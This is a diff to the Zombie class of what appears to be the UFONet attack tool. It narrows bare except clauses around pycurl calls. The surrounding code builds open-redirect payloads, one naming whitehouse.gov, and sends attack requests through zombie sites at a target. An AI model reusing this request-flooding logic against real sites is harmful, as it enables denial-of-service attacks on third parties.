@@ -50,14 +50,14 @@ class Zombie: # class representing a zombie
         if self.ufo.head == True:
             try:
                 c.setopt(pycurl.URL, self.zombie) # set 'self.zombie' target
-            except:
+            except (pycurl.error, TypeError, ValueError): # was: bare except | pycurl rejects non bytes/str values and non-ascii text -> retry as utf-8 bytes
                 c.setopt(pycurl.URL, self.zombie.encode('utf-8')) 
             c.setopt(pycurl.NOBODY, True) # use HEAD
         if self.payload == True:
             payload = self.zombie + "https://www.whitehouse.gov" # Open Redirect payload [requested by all UFONet motherships ;-)]
             try:
                 c.setopt(pycurl.URL, payload) # set 'self.zombie' payload
-            except:
+            except (pycurl.error, TypeError, ValueError): # was: bare except | pycurl rejects non bytes/str values and non-ascii text -> retry as utf-8 bytes
                 c.setopt(pycurl.URL, payload.encode('utf-8'))
             c.setopt(pycurl.NOBODY, 0) # use GET
         #if self.ufo.external == True:
@@ -69,7 +69,7 @@ class Zombie: # class representing a zombie
         #    external = external_service + options.target
         #    try:
         #        c.setopt(pycurl.URL, external) # external HEAD check before to attack
-        #    except:
+        #    except (pycurl.error, TypeError, ValueError): # same pattern as the live setopt blocks above
         #        c.setopt(pycurl.URL, external.encode('utf-8'))
         #    c.setopt(pycurl.NOBODY, 0) # use GET
         if self.attack_mode == True:
@@ -94,7 +94,7 @@ class Zombie: # class representing a zombie
                 print("[Info] [Zombies] Payload:", url_attack)
             try:
                 c.setopt(pycurl.URL, url_attack) # GET connection on target site
-            except:
+            except (pycurl.error, TypeError, ValueError): # was: bare except | pycurl rejects non bytes/str values and non-ascii text -> retry as utf-8 bytes
                 c.setopt(pycurl.URL, url_attack.encode('utf-8')) 
             c.setopt(pycurl.NOBODY, 0)  # use GET
         # set fake headers (important: no-cache)
@@ -183,20 +183,20 @@ class Zombie: # class representing a zombie
                 try:
                     c.perform()
                     self.connection_failed = False
-                except:
+                except Exception:  # was: bare except | retry loop: c.perform() (pycurl.error) plus callback/attribute errors behave as a failed retry
                     self.connection_failed = True
 
         if self.ufo.head == True: # HEAD reply
             try:
                 reply = b.getvalue().decode('utf-8')
-            except:
+            except (ValueError, IndexError, KeyError, AttributeError, TypeError): # was: bare except | UnicodeDecodeError (a ValueError) on non-utf8 headers -> hand back the raw bytes
                 try:
                     reply = b.getvalue()
-                except:
+                except (AttributeError, TypeError): # was: bare except | buffer without getvalue()/wrong type
                     reply = None
             try:
                 code_reply = c.getinfo(pycurl.HTTP_CODE)
-            except:
+            except (pycurl.error, TypeError, ValueError, AttributeError): # was: bare except | bad/invalid getinfo option -> no reply code
                 code_reply = 0
             if reply:
                 if options.verbose:
@@ -209,10 +209,10 @@ class Zombie: # class representing a zombie
         if self.ufo.external == True: # External reply
             try:
                 external_reply = h.getvalue().decode('utf-8')
-            except:
+            except (ValueError, IndexError, KeyError, AttributeError, TypeError): # was: bare except | UnicodeDecodeError (a ValueError) on non-utf8 body -> hand back the raw bytes
                 try:
                     external_reply = h.getvalue()
-                except:
+                except (AttributeError, TypeError): # was: bare except | buffer without getvalue()/wrong type
                     external_reply = None
             if external_reply:
                 if options.verbose:
@@ -222,10 +222,10 @@ class Zombie: # class representing a zombie
         if self.payload == True: # Payloads reply
             try:
                 payload_reply = h.getvalue().decode('utf-8')
-            except:
+            except (ValueError, IndexError, KeyError, AttributeError, TypeError): # was: bare except | UnicodeDecodeError (a ValueError) on non-utf8 body -> hand back the raw bytes
                 try:
                     payload_reply = h.getvalue()
-                except:
+                except (AttributeError, TypeError): # was: bare except | buffer without getvalue()/wrong type
                     payload_reply = None
             if payload_reply:
                 if options.verbose:
@@ -235,22 +235,22 @@ class Zombie: # class representing a zombie
         if self.attack_mode == True: # Attack mode reply
             try:
                 attack_reply = h.getvalue().decode('utf-8')
-            except:
+            except (ValueError, IndexError, KeyError, AttributeError, TypeError): # was: bare except | UnicodeDecodeError (a ValueError) on non-utf8 body -> hand back the raw bytes
                 try:
                     attack_reply = h.getvalue()
-                except:
+                except (AttributeError, TypeError): # was: bare except | buffer without getvalue()/wrong type
                     attack_reply = None
             try:
                 reply_code = c.getinfo(c.RESPONSE_CODE)
-            except:
+            except (pycurl.error, TypeError, ValueError, AttributeError): # was: bare except | bad/invalid getinfo option (or missing c.RESPONSE_CODE) -> no reply code
                 reply_code = 0
             try:
                 reply_time = c.getinfo(c.TOTAL_TIME)
-            except:
+            except (pycurl.error, TypeError, ValueError, AttributeError): # was: bare except | bad/invalid getinfo option -> no reply time
                 reply_time = 0
             try:
                 reply_size = len(attack_reply)
-            except:
+            except TypeError: # was: bare except | reply without a length
                 reply_size = 0
             if options.verbose:
                 print("[Info] [AI] [Zombies] "+self.zombie+" -> REPLY (HTTP Code: "+ str(reply_code)+" | Time: "+str(reply_time)+" | Size: " + str(reply_size)+")")
